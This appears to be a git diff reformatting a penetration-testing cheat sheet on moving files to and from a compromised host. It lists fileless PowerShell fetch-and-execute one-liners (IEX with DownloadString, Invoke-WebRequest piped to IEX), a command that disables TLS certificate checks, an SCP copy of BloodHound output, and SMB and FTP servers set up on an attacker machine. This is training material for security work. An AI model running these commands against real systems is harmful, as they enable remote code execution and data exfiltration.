@@ -176,10 +176,10 @@ Download a file using cURL
 
 `curl -o /tmp/LinEnum.sh https://raw.githubusercontent.com/rebootuser/LinEnum/master/LinEnum.sh	`
 
- Download a file using PHP
+ Download a file using PHP:
 `php -r '$file = file_get_contents("https://<snip>/LinEnum.sh"); file_put_contents("LinEnum.sh",$file);'`
 
-Upload a file using SCP
+Upload a file using SCP:
 `scp C:\Temp\bloodhound.zip user@10.10.10.150:/tmp/bloodhound.zip`
 
 Download a file using SCP
@@ -192,33 +192,42 @@ Invoke-WebRequest using a Chrome User Agent
 
 ## PowerShell Base64 Encode & Decode
 
-Encode on Linux: `cat [file] | base64 -w 0`
-Decode on Windows: `[IO.File]::WriteAllBytes("[path]", [Convert]::FromBase64String("[base64_string]"))`
-Verify MD5 Hash: `(Linux): md5sum [file]`
-Verify MD5 Hash `(Windows): Get-FileHash [path] -Algorithm md5`
+* Encode on Linux:  `cat [file] | base64 -w 0`
+
+* Decode on Windows:  `[IO.File]::WriteAllBytes("[path]", [Convert]::FromBase64String("[base64_string]"))`
+
+* Verify MD5 Hash:  `(Linux): md5sum [file]`
+
+* Verify MD5 Hash `(Windows): Get-FileHash [path] -Algorithm md5`
 
 
 Explanation: Encodes a file into a base64 string on Linux, then decodes it back to a file on Windows. Useful for small files and when network restrictions are in place.
 
 ## PowerShell Web Downloads
 
-Download File:` (New-Object Net.WebClient).DownloadFile('[URL]', '[local_path]')`
-Fileless Execution:` IEX (New-Object Net.WebClient).DownloadString('[URL]')`
-Invoke-WebRequest: `Invoke-WebRequest [URL] -OutFile [local_path]`
-Bypass IE Configuration Error: `Invoke-WebRequest [URL] -UseBasicParsing | IEX`
-Bypass SSL/TLS Errors: `[System.Net.ServicePointManager]::ServerCertificateValidationCallback = {$true}`
+* Download File:  ` (New-Object Net.WebClient).DownloadFile('[URL]', '[local_path]')`
+* Fileless Execution:  ` IEX (New-Object Net.WebClient).DownloadString('[URL]')`
+* Invoke-WebRequest:   `Invoke-WebRequest [URL] -OutFile [local_path]`
+* Bypass IE Configuration Error:   `Invoke-WebRequest [URL] -UseBasicParsing | IEX`
+* Bypass SSL/TLS Errors:   `[System.Net.ServicePointManager]::ServerCertificateValidationCallback = {$true}`
+
 Explanation: Leverages HTTP/HTTPS to download files or execute scripts directly from the web.
 SMB Downloads
 
 Create SMB Server (Linux): `sudo impacket-smbserver [share_name] [share_path]`
+
 Optional: `Set Username/Password: -user [username] -password [password]`
+
 Copy from SMB Server (Windows): `copy \\\[IP]\\[share_name]\\[file] [local_path]`
+
 Mount SMB Share (Windows): `net use [drive_letter]: \\\[IP]\\[share_name] /user:[username] [password]`
 Explanation: Sets up an SMB server on the attacker's machine to share files with the Windows target.
 FTP Downloads
 
 Install FTP Server (Linux): `sudo pip3 install pyftpdlib`
-Start FTP Server: `sudo python3 -m pyftpdlib --port 21 (Anonymous access by default)`
+
+Start FTP Server:  `sudo python3 -m pyftpdlib --port 21 (Anonymous access by default)`
+
 Download with PowerShell:` (New-Object Net.WebClient).DownloadFile('ftp://[IP]/[file]', '[local_path]')`
 
 
